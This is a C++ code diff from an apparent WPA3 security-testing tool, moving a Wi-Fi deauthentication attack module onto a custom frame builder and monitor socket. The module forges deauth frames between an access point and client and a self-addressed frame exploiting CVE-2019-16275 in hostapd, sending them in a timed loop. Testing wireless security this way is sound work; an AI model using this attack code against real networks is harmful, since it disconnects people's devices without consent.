@@ -1,9 +1,10 @@
 #include <chrono>
 #include <nlohmann/json.hpp>
-#include <tins/tins.h>
 #include "net_parser/dot11/dot11_defs.h"
+#include "net_parser/dot11/mgmt.h"
 #include "attacks/DoS_soft/deauth/deauth.h"
 #include "attacks/components/setup_connections.h"
+#include "attacks/mc_mitm/MonitorSocket.h"
 #include "attacks/mc_mitm/wifi_util.h"
 #include "ex_program/hostapd/hostapd_helper.h"
 #include "interrupt.h"
@@ -14,15 +15,9 @@
 namespace wpa3_tester::deauth_attack {
 using namespace std;
 using namespace filesystem;
-using namespace Tins;
 using namespace chrono;
-RadioTap make_deauth(const MacAddr &ap_mac, const MacAddr &sta_mac) {
-	Dot11Deauthentication frame(tins_mac(sta_mac), tins_mac(ap_mac));
-	frame.addr3(tins_mac(ap_mac));  // BSSID
-	frame.reason_code(dot11::REASON_CLASS3_FRAME_NONASSOC); // required by sme_event_unprot_disconnect
-	RadioTap rt{};
-	rt.inner_pdu(frame);
-	return rt;
+frame_raw_t make_deauth(const MacAddr &ap_mac, const MacAddr &sta_mac) {
+	return dot11::make_deauth(sta_mac, ap_mac, ap_mac);
 }
 // CVE-2019-16275 (w1.fi/security/2019-7) "AP mode PMF disconnection protection bypass"
 // deauth addressed TO the AP with SA=AP_MAC (self-addressed)
@@ -30,13 +25,8 @@ RadioTap make_deauth(const MacAddr &ap_mac, const MacAddr &sta_mac) {
 //		- unpatched hostapd 2.9 processes it -> triggers nl80211 INTERFACE-DISABLED, breaking the client's SA Query
 // - on MODERN kernels (5.x+): mac80211 appears to filter SA=own_addr frames before they reach hostapd
 //   The hostapd 2.10 patch (silently drop SA==own_addr before processing)
-static RadioTap make_cve_deauth(const MacAddr &ap_mac) {
-	Dot11Deauthentication frame(tins_mac(ap_mac), tins_mac(ap_mac)); // DA=AP, SA=AP (self-addressed)
-	frame.addr3(tins_mac(ap_mac));
-	frame.reason_code(dot11::REASON_CLASS3_FRAME_NONASSOC);
-	RadioTap rt{};
-	rt.inner_pdu(frame);
-	return rt;
+static frame_raw_t make_cve_deauth(const MacAddr &ap_mac) {
+	return dot11::make_deauth(ap_mac, ap_mac, ap_mac);
 }
 void setup_attack(RunStatus &rs) {
 	// WPA2-PSK does not emit EAPOL-4WAY-HS-COMPLETED; use AP-STA-CONNECTED instead
@@ -47,16 +37,17 @@ void run_attack(RunStatus &rs) {
 	rs.start_observers();
 	const MacAddr ap_mac = rs.get_actor("ap").get(SK::mac);
 	const MacAddr sta_mac = rs.get_actor("client").get(SK::mac);
-	const string iface = rs.get_actor("attacker").get(SK::iface);
+	const auto attacker = rs.get_actor("attacker");
+	const MonitorSocket sender(attacker->get(SK::iface), attacker[SK::netns]);
+	const Channel ch = attacker->get_channel();
 	interruptible_sleep(seconds(att_cfg.at("sleep_before_sec")));
 	log(LogLevel::INFO, "Deauth attack START");
-	PacketSender sender{ iface };
-	RadioTap frame = make_deauth(ap_mac, sta_mac);
-	RadioTap cve_frame = make_cve_deauth(ap_mac);
+	const auto frame     = make_deauth(ap_mac, sta_mac);
+	const auto cve_frame = make_cve_deauth(ap_mac);
 	const auto end = steady_clock::now() + seconds(att_cfg.at("attack_time"));
 	while(steady_clock::now() < end) {
-		sender.send(frame);
-		sender.send(cve_frame);
+		sender.send(frame, ch);
+		sender.send(cve_frame, ch);
 		interruptible_sleep(milliseconds(att_cfg.at("ms_interval")));
 	}
 	log(LogLevel::INFO, "Deauth attack END");
